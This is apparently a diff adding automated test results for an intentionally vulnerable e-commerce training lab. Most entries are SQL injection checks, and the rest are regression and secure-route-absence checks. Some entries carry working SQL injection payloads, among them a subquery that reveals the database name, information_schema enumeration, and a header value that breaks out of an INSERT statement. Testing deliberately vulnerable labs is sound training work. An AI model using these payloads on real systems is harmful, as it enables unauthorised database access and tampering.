+        "response": "{\"success\":true,\"product\":{\"id\":1,\"sku\":\"SKU001\",\"name\":\"Smart Watch Series 8\",\"slug\":\"smart-watch-series-8\",\"description\":\"Track fitness, heart rate, and notifications on your wrist. Designed for everyday use with a focus on quality and value.\",\"short_description\":\"Track fitness, heart rate, and notifications on your wrist.\",\"price\":\"249.99\",\"compare_at_price\":null,\"cost_price\":null,\"category_id\":1,\"brand\":\"TimeTech\",\"weight\":null,\"dimensions\":null,\"is_featured\":0,\"track_inventory\":1,\"stock_quantity\":100,\"low_stock_threshold\":10}}"
+      },
+      "setup": [],
+      "evidence": "200 in 7ms :: {\"success\":true,\"product\":{\"id\":1,\"sku\":\"SKU001\",\"name\":\"Smart Watch Series 8\",\"slug\":\"smart-watch-series-8\",\"description\":\"Track fitness, heart rate, and notifications on your wrist. Designed for everyday use with a focus on quality and va",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-050",
+      "category": "database-specific",
+      "challengeId": "CH-032",
+      "name": "Subquery injection",
+      "mode": "vulnerable",
+      "endpoint": "/api/metadata/dbms",
+      "method": "GET",
+      "parameter": "query",
+      "payload": "(SELECT DATABASE())",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "shopease_lab"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 5,
+        "response": "{\"success\":true,\"rows\":[{\"(SELECT DATABASE())\":\"shopease_lab\"}]}"
+      },
+      "setup": [],
+      "evidence": "200 in 5ms :: {\"success\":true,\"rows\":[{\"(SELECT DATABASE())\":\"shopease_lab\"}]}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-051",
+      "category": "database-specific",
+      "challengeId": "CH-031",
+      "name": "information_schema enumeration",
+      "mode": "vulnerable",
+      "endpoint": "/api/metadata/enumerate",
+      "method": "GET",
+      "parameter": "category",
+      "payload": "shopease_lab",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"metadata\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 3,
+        "response": "{\"success\":true,\"metadata\":[{\"table_name\":\"products\",\"column_name\":\"id\",\"data_type\":\"int\"},{\"table_name\":\"products\",\"column_name\":\"sku\",\"data_type\":\"varchar\"},{\"table_name\":\"products\",\"column_name\":\"name\",\"data_type\":\"varchar\"},{\"table_name\":\"products\",\"column_name\":\"slug\",\"data_type\":\"varchar\"},{\"table_name\":\"products\",\"column_name\":\"description\",\"data_type\":\"text\"},{\"table_name\":\"products\",\"column_name\":\"short_description\",\"data_type\":\"varchar\"},{\"table_name\":\"products\",\"column_name\":\"price\",\"data_type\":\"decimal\"},{\"table_name\":\"products\",\"column_name\":\"compare_at_price\",\"data_type\":\"decimal\"},{\"table_name\":\"products\",\"column_name\":\"cost_price\",\"data_type\":\"decimal\"},{\"table_name\":\"products\",\"column_name\":\"category_id\",\"data_type\":\"int\"},{\"table_name\":\"products\",\"column_name\":\"brand\",\"da"
+      },
+      "setup": [],
+      "evidence": "200 in 3ms :: {\"success\":true,\"metadata\":[{\"table_name\":\"products\",\"column_name\":\"id\",\"data_type\":\"int\"},{\"table_name\":\"products\",\"column_name\":\"sku\",\"data_type\":\"varchar\"},{\"table_name\":\"products\",\"column_name\":\"name\",\"data_type\":\"varchar\"},{\"table_name",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-052",
+      "category": "database-specific",
+      "challengeId": "CH-039",
+      "name": "OOB callback simulation",
+      "mode": "vulnerable",
+      "endpoint": "/api/search/oob",
+      "method": "GET",
+      "parameter": "q",
+      "payload": "x",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"oob\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 4,
+        "response": "{\"success\":true,\"rows\":[{\"id\":48,\"sku\":\"SKU048\",\"name\":\"Chocolate Box\",\"slug\":\"chocolate-box\",\"description\":\"Assorted chocolate box for gifting. Designed for everyday use with a focus on quality and value.\",\"short_description\":\"Assorted chocolate box for gifting.\",\"price\":\"14.99\",\"compare_at_price\":null,\"cost_price\":null,\"category_id\":8,\"brand\":\"CocoaPure\",\"weight\":null,\"dimensions\":null,\"is_featured\":0,\"is_active\":1,\"track_inventory\":1,\"stock_quantity\":100,\"low_stock_threshold\":10,\"meta_title\":null,\"meta_description\":null,\"created_at\":\"2026-11-26T10:36:21.000Z\",\"updated_at\":\"2026-11-26T10:36:21.000Z\"}],\"oob\":[]}"
+      },
+      "setup": [],
+      "evidence": "200 in 4ms :: {\"success\":true,\"rows\":[{\"id\":48,\"sku\":\"SKU048\",\"name\":\"Chocolate Box\",\"slug\":\"chocolate-box\",\"description\":\"Assorted chocolate box for gifting. Designed for everyday use with a focus on quality and value.\",\"short_description\":\"Assorted cho",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-053",
+      "category": "database-specific",
+      "challengeId": "CH-030",
+      "name": "SQL metacharacter in header",
+      "mode": "vulnerable",
+      "endpoint": "/api/headers/process",
+      "method": "GET",
+      "parameter": "X-Forwarded-For",
+      "payload": "1.2.3.4', 'ua-injected', '{\"injected\":true}', 201)-- -",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "success"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 4,
+        "response": "{\"success\":true,\"message\":\"Header processed\"}"
+      },
+      "setup": [],
+      "evidence": "200 in 4ms :: {\"success\":true,\"message\":\"Header processed\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Medium"
+    },
+    {
+      "testId": "TC-054",
+      "category": "regression",
+      "challengeId": null,
+      "name": "Home product listing",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/list",
+      "method": "GET",
+      "parameter": "limit",
+      "payload": "8",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"products\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 2,
+        "response": "{\"success\":true,\"count\":8,\"products\":[{\"id\":1,\"sku\":\"SKU001\",\"name\":\"Smart Watch Series 8\",\"slug\":\"smart-watch-series-8\",\"description\":\"Track fitness, heart rate, and notifications on your wrist. Designed for everyday use with a focus on quality and value.\",\"short_description\":\"Track fitness, heart rate, and notifications on your wrist.\",\"price\":\"249.99\",\"category_id\":1,\"brand\":\"TimeTech\",\"is_featured\":0,\"stock_quantity\":100,\"created_at\":\"2026-11-26T10:36:21.000Z\"},{\"id\":2,\"sku\":\"SKU002\",\"name\":\"Wireless Headphones\",\"slug\":\"wireless-headphones\",\"description\":\"Immersive sound with active noise cancellation. Designed for everyday use with a focus on quality and value.\",\"short_description\":\"Immersive sound with active noise cancellation.\",\"price\":\"129.99\",\"category_id\":1,\"brand\":\"SoundWave\",\""
+      },
+      "setup": [],
+      "evidence": "200 in 2ms :: {\"success\":true,\"count\":8,\"products\":[{\"id\":1,\"sku\":\"SKU001\",\"name\":\"Smart Watch Series 8\",\"slug\":\"smart-watch-series-8\",\"description\":\"Track fitness, heart rate, and notifications on your wrist. Designed for everyday use with a focus on qu",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-055",
+      "category": "regression",
+      "challengeId": null,
+      "name": "Category listing",
+      "mode": "vulnerable",
+      "endpoint": "/api/categories/list",
+      "method": "GET",
+      "parameter": null,
+      "payload": "",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"categories\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 2,
+        "response": "{\"success\":true,\"categories\":[{\"id\":1,\"name\":\"Electronics\",\"slug\":\"electronics\",\"description\":\"Gadgets and electronic accessories\",\"parent_id\":null},{\"id\":2,\"name\":\"Home & Living\",\"slug\":\"home-living\",\"description\":\"Home essentials and decor\",\"parent_id\":null},{\"id\":3,\"name\":\"Beauty & Care\",\"slug\":\"beauty-care\",\"description\":\"Beauty and personal care\",\"parent_id\":null},{\"id\":4,\"name\":\"Sports\",\"slug\":\"sports\",\"description\":\"Sports and fitness gear\",\"parent_id\":null},{\"id\":5,\"name\":\"Books\",\"slug\":\"books\",\"description\":\"Books and stationery\",\"parent_id\":null},{\"id\":6,\"name\":\"Clothing\",\"slug\":\"clothing\",\"description\":\"Apparel and fashion\",\"parent_id\":null},{\"id\":7,\"name\":\"Toys\",\"slug\":\"toys\",\"description\":\"Toys and games\",\"parent_id\":null},{\"id\":8,\"name\":\"Food\",\"slug\":\"food\",\"description\":\"Foo"
+      },
+      "setup": [],
+      "evidence": "200 in 2ms :: {\"success\":true,\"categories\":[{\"id\":1,\"name\":\"Electronics\",\"slug\":\"electronics\",\"description\":\"Gadgets and electronic accessories\",\"parent_id\":null},{\"id\":2,\"name\":\"Home & Living\",\"slug\":\"home-living\",\"description\":\"Home essentials and deco",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-056",
+      "category": "regression",
+      "challengeId": null,
+      "name": "Cart view",
+      "mode": "vulnerable",
+      "endpoint": "/api/cart",
+      "method": "GET",
+      "parameter": "sessionId",
+      "payload": "shopease-frontend",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "success"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 2,
+        "response": "{\"success\":true,\"cart\":[]}"
+      },
+      "setup": [],
+      "evidence": "200 in 2ms :: {\"success\":true,\"cart\":[]}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-057",
+      "category": "regression",
+      "challengeId": null,
+      "name": "Review listing",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/reviews",
+      "method": "GET",
+      "parameter": "product_id",
+      "payload": "1",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"reviews\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 2,
+        "response": "{\"success\":true,\"reviews\":[{\"id\":13,\"rating\":5,\"title\":\"Nice\",\"content\":\"Nice!\",\"created_at\":\"2026-11-26T15:29:10.000Z\",\"first_name\":\"1\",\"last_name\":\"User\"},{\"id\":12,\"rating\":5,\"title\":\"Nice\",\"content\":\"Nice!\",\"created_at\":\"2026-11-26T15:25:44.000Z\",\"first_name\":\"1\",\"last_name\":\"User\"},{\"id\":11,\"rating\":5,\"title\":\"Nice\",\"content\":\"Nice!\",\"created_at\":\"2026-11-26T14:50:52.000Z\",\"first_name\":\"1\",\"last_name\":\"User\"},{\"id\":10,\"rating\":5,\"title\":\"Nice\",\"content\":\"Nice!\",\"created_at\":\"2026-11-26T14:41:14.000Z\",\"first_name\":\"1\",\"last_name\":\"User\"},{\"id\":9,\"rating\":5,\"title\":\"Nice\",\"content\":\"Nice!\",\"created_at\":\"2026-11-26T14:40:16.000Z\",\"first_name\":\"1\",\"last_name\":\"User\"},{\"id\":8,\"rating\":5,\"title\":\"Nice\",\"content\":\"Nice!\",\"created_at\":\"2026-11-26T14:23:42.000Z\",\"first_name\":\"1\",\"last_name\":\"Us"
+      },
+      "setup": [],
+      "evidence": "200 in 2ms :: {\"success\":true,\"reviews\":[{\"id\":13,\"rating\":5,\"title\":\"Nice\",\"content\":\"Nice!\",\"created_at\":\"2026-11-26T15:29:10.000Z\",\"first_name\":\"1\",\"last_name\":\"User\"},{\"id\":12,\"rating\":5,\"title\":\"Nice\",\"content\":\"Nice!\",\"created_at\":\"2026-11-26T15:25",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-058",
+      "category": "regression",
+      "challengeId": null,
+      "name": "Challenge catalog",
+      "mode": "vulnerable",
+      "endpoint": "/api/challenges/catalog",
+      "method": "GET",
+      "parameter": null,
+      "payload": "",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"total\":50"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 2,
+        "response": "{\"success\":true,\"catalog\":[{\"challengeId\":\"CH-001\",\"title\":\"Login Authentication Bypass\",\"category\":\"authentication\",\"difficulty\":\"beginner\",\"points\":10,\"is_active\":true,\"page\":\"/login\"},{\"challengeId\":\"CH-002\",\"title\":\"Registration SQL Injection\",\"category\":\"authentication\",\"difficulty\":\"beginner\",\"points\":10,\"is_active\":true,\"page\":\"/register\"},{\"challengeId\":\"CH-003\",\"title\":\"Product Search Error-Based\",\"category\":\"search\",\"difficulty\":\"beginner\",\"points\":10,\"is_active\":true,\"page\":\"/search\"},{\"challengeId\":\"CH-004\",\"title\":\"Product Search UNION-Based\",\"category\":\"search\",\"difficulty\":\"beginner\",\"points\":10,\"is_active\":true,\"page\":\"/search\"},{\"challengeId\":\"CH-007\",\"title\":\"Category Filter Numeric SQLi\",\"category\":\"categories\",\"difficulty\":\"beginner\",\"points\":10,\"is_active\":true,\"page\":"
+      },
+      "setup": [],
+      "evidence": "200 in 2ms :: {\"success\":true,\"catalog\":[{\"challengeId\":\"CH-001\",\"title\":\"Login Authentication Bypass\",\"category\":\"authentication\",\"difficulty\":\"beginner\",\"points\":10,\"is_active\":true,\"page\":\"/login\"},{\"challengeId\":\"CH-002\",\"title\":\"Registration SQL Inj",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-059",
+      "category": "regression",
+      "challengeId": null,
+      "name": "Current-user leaderboard",
+      "mode": "vulnerable",
+      "endpoint": "/api/challenges/leaderboard",
+      "method": "GET",
+      "parameter": null,
+      "payload": "",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"leaderboard\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 3,
+        "response": "{\"success\":true,\"leaderboard\":[{\"user_id\":1,\"email\":\"admin@shopease.com\",\"first_name\":\"1\",\"last_name\":\"User\",\"completed_count\":50,\"total_points\":\"815\"}]}"
+      },
+      "setup": [],
+      "evidence": "200 in 3ms :: {\"success\":true,\"leaderboard\":[{\"user_id\":1,\"email\":\"admin@shopease.com\",\"first_name\":\"1\",\"last_name\":\"User\",\"completed_count\":50,\"total_points\":\"815\"}]}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-060",
+      "category": "secure-absence",
+      "challengeId": null,
+      "name": "Secure login route is not deployed",
+      "mode": "absence",
+      "endpoint": "/api/auth/login-secure",
+      "method": "POST",
+      "parameter": "email",
+      "payload": {
+        "email": "x",
+        "password": "x"
+      },
+      "expected": {
+        "status": [
+          404
+        ],
+        "contains": [
+          "Endpoint not found"
+        ]
+      },
+      "actual": {
+        "status": 404,
+        "elapsedMs": 2,
+        "response": "{\"error\":\"Endpoint not found\"}"
+      },
+      "setup": [],
+      "evidence": "404 in 2ms :: {\"error\":\"Endpoint not found\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-061",
+      "category": "secure-absence",
+      "challengeId": null,
+      "name": "Secure product search route is not deployed",
+      "mode": "absence",
+      "endpoint": "/api/products/search-secure",
+      "method": "GET",
+      "parameter": "q",
+      "payload": "x",
+      "expected": {
+        "status": [
+          404
+        ],
+        "contains": [
+          "Endpoint not found"
+        ]
+      },
+      "actual": {
+        "status": 404,
+        "elapsedMs": 2,
+        "response": "{\"error\":\"Endpoint not found\"}"
+      },
+      "setup": [],
+      "evidence": "404 in 2ms :: {\"error\":\"Endpoint not found\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-062",
+      "category": "secure-absence",
+      "challengeId": null,
+      "name": "Secure checkout route is not deployed",
+      "mode": "absence",
+      "endpoint": "/api/checkout-secure",
+      "method": "POST",
+      "parameter": "x",
+      "payload": {},
+      "expected": {
+        "status": [
+          404
+        ],
+        "contains": [
+          "Endpoint not found"
+        ]
+      },
+      "actual": {
+        "status": 404,
+        "elapsedMs": 1,
+        "response": "{\"error\":\"Endpoint not found\"}"
+      },
+      "setup": [],
+      "evidence": "404 in 1ms :: {\"error\":\"Endpoint not found\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-063",
+      "category": "secure-absence",
+      "challengeId": null,
+      "name": "Secure admin route is not deployed",
+      "mode": "absence",
+      "endpoint": "/api/admin/users-secure",
+      "method": "GET",
+      "parameter": "search",
+      "payload": "x",
+      "expected": {
+        "status": [
+          404
+        ],
+        "contains": [
+          "Endpoint not found"
+        ]
+      },
+      "actual": {
+        "status": 404,
+        "elapsedMs": 1,
+        "response": "{\"error\":\"Endpoint not found\"}"
+      },
+      "setup": [],
+      "evidence": "404 in 1ms :: {\"error\":\"Endpoint not found\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Info"
+    }
+  ]
+}
